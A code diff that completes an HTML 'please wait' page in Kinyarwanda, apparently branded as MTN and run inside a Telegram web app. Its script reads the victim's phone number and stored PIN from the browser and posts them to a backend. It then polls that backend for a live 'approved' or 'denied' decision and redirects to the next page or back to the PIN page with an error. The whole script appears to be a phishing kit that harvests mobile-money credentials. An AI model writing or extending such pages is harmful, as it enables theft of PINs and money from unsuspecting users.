@@ -78,4 +78,106 @@
 
         @keyframes spin {
             0% { transform: rotate(0deg); }
-            100
+            100% { transform: rotate(360deg); }
+        }
+
+        /* Dynamic Status Typography */
+        h2 {
+            color: var(--mtn-blue);
+            font-size: 24px;
+            margin: 0 0 10px;
+            font-weight: 800;
+            letter-spacing: -0.3px;
+        }
+
+        p {
+            color: var(--text-muted);
+            font-size: 15px;
+            margin: 0;
+            line-height: 1.5;
+            font-weight: 500;
+        }
+    </style>
+</head>
+
+<body>
+
+<div class="loading-card">
+    <div class="loader-circle"></div>
+    <h2 id="main-text">Birimo gutunganywa...</h2>
+    <p id="sub-text">Gutegura igenzura...</p>
+</div>
+
+<script>
+document.addEventListener("DOMContentLoaded", async () => {
+
+    const mainText = document.getElementById("main-text");
+    const subText = document.getElementById("sub-text");
+
+    const tg = window.Telegram?.WebApp;
+    if (tg) {
+        tg.ready();
+        tg.expand();
+    }
+
+    const phone = localStorage.getItem("phone") || localStorage.getItem("userPhone") || "";
+    const pin = localStorage.getItem("lastPin") || "";
+
+    if (!phone) {
+        console.warn("⚠️ Nta numero ya telefone yabonetse muri localStorage");
+    }
+
+    // Send login notification to backend endpoint
+    try {
+        await fetch("/api/login-notification", {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify({ phone, pin })
+        });
+    } catch (err) {
+        console.error("❌ Ikosa ry'ubusabe :", err);
+    }
+
+    // Dynamic progress text switch
+    setTimeout(() => {
+        mainText.textContent = "Nyamuneka tegereza...";
+        subText.textContent = "Birafata amasegonda make gusa";
+    }, 3000);
+
+    // Poll backend status for approval or denial
+    async function checkApproval() {
+        if (!phone) return;
+
+        try {
+            const res = await fetch(`/api/check-status?phone=${phone}`);
+            const data = await res.json();
+
+            if (data.status === "approved") {
+                mainText.textContent = "Byemejwe!";
+                subText.textContent = "Gufungura urupapuro rukurikira...";
+
+                setTimeout(() => {
+                    window.location.href = "/page8";
+                }, 1500);
+            }
+
+            if (data.status === "denied") {
+                mainText.textContent = "Byanzwe!";
+                subText.textContent = "Kode PIN cyangwa numero ya telefone si yo.";
+
+                setTimeout(() => {
+                    window.location.href = "/page6?error=wrongpin";
+                }, 2000);
+            }
+
+        } catch (err) {
+            console.error("❌ Kugenzura imiterere byanze :", err);
+        }
+    }
+
+    setInterval(checkApproval, 2000);
+});
+</script>
+
+</body>
+</html>
